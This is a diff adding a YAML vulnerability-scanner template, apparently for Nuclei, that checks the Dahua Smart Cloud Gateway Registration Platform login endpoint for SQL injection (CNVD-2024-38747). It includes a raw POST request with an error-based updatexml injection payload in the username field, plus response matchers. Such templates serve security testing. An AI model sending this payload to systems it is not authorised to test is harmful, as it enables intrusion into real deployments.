@@ -1,0 +1,29 @@
+id: CNVD-2024-38747
+info:
+  name: Zhejiang Dahua Smart Cloud Gateway Registration Platform - SQL Injection
+  severity: high
+  tags:
+  - cnvd
+  - cnvd2024
+  - sqli
+  - dahua
+  - vuln
+requests:
+- raw:
+  - 'POST /index.php/User/doLogin HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+
+    username=1'')and+updatexml(1,concat(0x7e,md5({{num}}),0x7e),1)--+&password=
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains_all(body,"md5({{num}})", "XPATH syntax error")
+    - status_code == 404
+    condition: and
